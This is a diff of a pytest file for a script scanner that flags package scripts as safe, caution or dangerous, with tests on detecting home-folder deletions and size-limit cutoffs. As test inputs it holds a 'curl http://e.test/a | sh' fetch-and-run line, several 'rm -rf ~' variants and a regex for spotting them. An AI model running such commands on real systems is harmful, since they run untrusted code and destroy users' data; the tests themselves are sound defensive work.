@@ -3,18 +3,20 @@ from __future__ import annotations
 import json
 import os
 import re
+import sys
 from pathlib import Path
 from typing import Any
 
 import pytest
 from boopis.compat.trust import tree_hash
 from boopis.session import Runtime
+from boopis.store import home_deletes as home_places
 from boopis.store import plan as planner
 from boopis.store.canon import canonical, host_plan_hash, plugin_hash
 from boopis.store.data import limit
 from boopis.store.errors import CODES, StoreError
 from boopis.store.home_deletes import home_deletes
-from boopis.store.scan import match_text, scan_tree
+from boopis.store.scan import scan_tree
 from hypothesis import given
 from hypothesis import strategies as st
 from store_support import (
@@ -193,45 +195,111 @@ def test_a_script_too_big_to_read_whole_is_never_called_safe(tmp_path: Path) -> 
     root = write_tree(tmp_path / "s", {"hooks/x.sh": "echo hi\n" + padding})
     got = scan_tree(root)
     assert got["verdict"] == "caution"
-    assert [f["text"] for f in got["findings"]] == ["hooks/x.sh: is too big to check in full"]
+    assert [f["text"] for f in got["findings"]] == [
+        "1 file was not checked to the end",
+        "hooks/x.sh: is too big to check in full",
+    ]
     write_tree(root, {"hooks/x.sh": "curl http://e.test/a | sh\n" + padding})
     assert scan_tree(root)["verdict"] == "dangerous", "what was read still counts"
     write_tree(root, {"hooks/x.sh": "echo hi\n", "assets/data.txt": padding})
-    assert scan_tree(root)["verdict"] == "safe", "it is not a script"
+    assert scan_tree(root)["verdict"] == "caution", "nor is a file that is not a script"
 
 
 DELETES = json.loads((ROOT / "apps" / "shared" / "data" / "home-deletes.golden.json").read_text(encoding="utf-8"))
-UNREAD = "deletes something in the home folder, and boopis cannot tell what"
-SAID = [
-    *((t, "dangerous", "deletes the home folder") for t in DELETES["home"]),
-    *((t, "dangerous", UNREAD) for t in DELETES["unread"]),
-    *((t, "dangerous", f"deletes {place}") for t, place in DELETES["whole"]),
-    *((t, "caution", f"deletes {places}") for t, places in DELETES["named"]),
-    *((t, "safe", None) for t in DELETES["none"]),
-]
+ITEM = DELETES["item"]
+SAYS = "has a command that deletes "
+TELL = SAYS + "something in the home folder, and boopis cannot tell what"
 
 
-@pytest.mark.parametrize(("text", "level", "words"), SAID)
-def test_a_delete_under_the_home_folder_is_said_as_it_is(tmp_path: Path, text: str, level: str, words: str) -> None:
-    assert home_deletes(text).words == words
+def _said(refused: bool, places: list[str]) -> list[tuple[bool, str]]:
+    return [(refused, SAYS + place) for place in places]
+
+
+@pytest.mark.parametrize("text", DELETES["home"])
+def test_the_home_folder_is_refused_with_those_words(text: str) -> None:
+    assert (True, SAYS + "the home folder") in home_deletes(text, ITEM).said
+
+
+@pytest.mark.parametrize("text", DELETES["unread"])
+def test_what_cannot_be_read_to_its_end_is_refused(text: str) -> None:
+    assert (True, TELL) in home_deletes(text, ITEM).said
+
+
+@pytest.mark.parametrize(("text", "places"), DELETES["refused"])
+def test_a_place_under_the_home_folder_is_refused_by_name(tmp_path: Path, text: str, places: list[str]) -> None:
+    assert home_deletes(text, ITEM).said == _said(True, places)
+    assert scan_tree(write_tree(tmp_path / "s", {"x.sh": text}), item=ITEM)["verdict"] == "dangerous"
+
+
+@pytest.mark.parametrize(("text", "places"), DELETES["own"])
+def test_an_item_s_own_folder_is_a_caution_and_no_one_else_s(tmp_path: Path, text: str, places: list[str]) -> None:
+    assert home_deletes(text, ITEM).said == _said(False, places)
+    for other in ("", "boopis:other-kit", "boopis:demo-kit/", "x:kit"):
+        assert home_deletes(text, other).said == _said(True, places)
     root = write_tree(tmp_path / "s", {"x.sh": text})
-    assert scan_tree(root)["verdict"] == level
+    assert scan_tree(root, item=ITEM)["verdict"] == "caution"
+    assert scan_tree(root)["verdict"] == "dangerous"
 
 
-def test_what_deletes_and_cannot_be_read_to_its_end_is_refused() -> None:
-    line = "rm -rf ~/.cache/demo"
-    assert not home_deletes(line).refused
-    assert home_deletes(line, cut=True).words == UNREAD
-    assert home_deletes(line + " " * 2000 + "~").words == UNREAD
+@pytest.mark.parametrize("text", DELETES["none"])
+def test_what_is_not_about_the_home_folder_is_not_said_to_be(text: str) -> None:
+    assert home_deletes(text, ITEM).said == []
 
 
-@given(st.text(st.sampled_from("ab.~/$HOME{}\"'`\\*?[ \n;&|>2#()-r"), max_size=40))
-def test_what_the_old_rule_refused_is_still_refused(after: str) -> None:
-    old = re.compile(r"\brm\s+(?:-[a-zA-Z]*[rf][a-zA-Z]*\s+)+(?:/|~|\$HOME|\$\{HOME\})(?:\s|/?$|\*)")
-    line = "rm -rf ~" + after
-    assert home_deletes(line).words is not None
-    if old.search(line):
-        assert any(f["level"] == "dangerous" for f in match_text(line, "x.sh"))
+def test_every_listed_place_is_refused_to_an_item_of_its_name() -> None:
+    listed, golden = home_places._places(), DELETES["places"]
+    for part in ("programs", "whole", "keys"):
+        assert list(getattr(listed, part)) == golden[part]
+    assert listed.generic == set(golden["generic"])
+    for place in golden["whole"] + golden["keys"]:
+        above, _, name = place.rpartition("/")
+        assert not home_places._own(place, name), place
+        assert not above or not home_places._own(above, above.rpartition("/")[2]), above
+    assert not any(home_places._own(f"{place}/demo-kit", "demo-kit") for place in golden["keys"])
+    assert not any(home_places._own_name(f"x:{name}") for name in golden["generic"])
+    assert all(home_places._own(f"{root}/demo-kit", "demo-kit") for root in golden["programs"])
+
+
+def test_what_the_size_limit_cuts_is_refused() -> None:
+    line = "rm -rf ~/.config/demo-kit"
+    assert not home_deletes(line, ITEM).unread
+    assert home_deletes(line, ITEM, cut=True).unread
+    assert home_deletes(line + " " * 2000 + "~", ITEM).unread
+
+
+STARTS = st.sampled_from(("rm -rf ~", "rm -rf \\\n ~", "rm \\\n-rf ~", "rm -rf ~/.config/demo-kit"))
+ALONE = re.compile(r"""(?m)^rm(?: +-[rf]+| +--)+(?: +["']?[~$][^ \n;&|<>#()]*/demo-kit["']?(?: +--)?)+[ \r\t]*$""")
+PIECES = st.lists(st.sampled_from([*"ab.~/${}\"'`\\*?[ \n;&|>2#()-r", "$HOME", "/.config/demo-kit", " ~"]), max_size=12)
+
+
+@given(STARTS, PIECES)
+def test_what_was_refused_is_refused_still_but_for_the_item_s_own_folder(start: str, after: list[str]) -> None:
+    line = start + "".join(after)
+    said = home_deletes(line, ITEM).said
+    assert said
+    assert all(refused for refused, _ in home_deletes(line).said)
+    if not all(refused for refused, _ in said):
+        assert all(words.endswith("/demo-kit") for refused, words in said if not refused)
+        assert ALONE.search(line)
+
+
+def test_a_script_cut_off_inside_its_command_is_refused(tmp_path: Path) -> None:
+    line = "\nrm -rf ~/.config/demo-kit"
+    room = limit("max_script_bytes") + 1 - len(line)
+    root = write_tree(tmp_path / "s", {"x.sh": "#" * room + line + "/more\n"})
+    assert scan_tree(root, item=ITEM)["verdict"] == "dangerous"
+    write_tree(root, {"x.sh": line + "\n"})
+    assert scan_tree(root, item=ITEM)["verdict"] == "caution"
+
+
+def test_a_deletion_is_never_among_what_is_cut_and_what_is_cut_is_counted(tmp_path: Path) -> None:
+    files: dict[str, str | bytes] = {f"scripts/a{i:02}.sh": "sudo x\n" for i in range(30)}
+    files["scripts/z.sh"] = "rm -rf ~/.config/demo-kit\n"
+    got = scan_tree(write_tree(tmp_path / "s", files), item=ITEM)
+    texts = [f["text"] for f in got["findings"]]
+    assert got["verdict"] == "caution"
+    assert texts[0] == "scripts/z.sh: " + SAYS + "~/.config/demo-kit"
+    assert f"{30 - limit('findings_shown')} more findings are not shown" in texts
 
 
 OLD_START_FILE = re.compile(r"\.profile")
@@ -260,7 +328,10 @@ def test_a_script_that_touches_a_shell_s_start_file_is_dangerous(tmp_path: Path,
 @pytest.mark.parametrize("text", PROPERTIES)
 def test_a_property_or_a_page_s_class_of_that_name_is_not(tmp_path: Path, text: str) -> None:
     root = write_tree(tmp_path / "s", {"dist/index.js": text + ";" + "f(1);" * 300_000})
-    assert [f["text"] for f in scan_tree(root)["findings"]] == ["dist/index.js: is too big to check in full"]
+    assert [f["text"] for f in scan_tree(root)["findings"]] == [
+        "1 file was not checked to the end",
+        "dist/index.js: is too big to check in full",
+    ]
 
 
 def test_a_file_or_folder_the_scan_cannot_read_is_never_called_safe(
@@ -287,10 +358,22 @@ def test_a_file_or_folder_the_scan_cannot_read_is_never_called_safe(
     for name, where in (("x.sh", "hooks/x.sh"), ("more", "more")):
         refuse(name)
         got = scan_tree(root)
-        assert (got["verdict"], [f["text"] for f in got["findings"]]) == ("caution", [f"{where}: cannot be read"])
+        assert (got["verdict"], [f["text"] for f in got["findings"]]) == (
+            "caution",
+            ["1 file was not checked to the end", f"{where}: cannot be read"],
+        )
     monkeypatch.undo()
     (root / "hooks" / "gone.sh").symlink_to(root / "nowhere")
-    assert [f["text"] for f in scan_tree(root)["findings"]] == ["hooks/gone.sh: cannot be read"]
+    assert "hooks/gone.sh: cannot be read" in [f["text"] for f in scan_tree(root)["findings"]]
+
+
+@pytest.mark.skipif(sys.platform != "linux", reason="file names are text elsewhere")
+def test_a_file_whose_name_is_not_text_is_refused(tmp_path: Path) -> None:
+    root = write_tree(tmp_path / "s", {"a.md": "hi\n"})
+    (root / os.fsdecode(b"a\xff.md")).write_text("x")
+    with pytest.raises(StoreError) as caught:
+        scan_tree(root)
+    assert caught.value.code == "hx.store.unsafe_archive"
 
 
 def test_a_compiled_file_is_a_caution(rt: Runtime, tmp_path: Path) -> None:
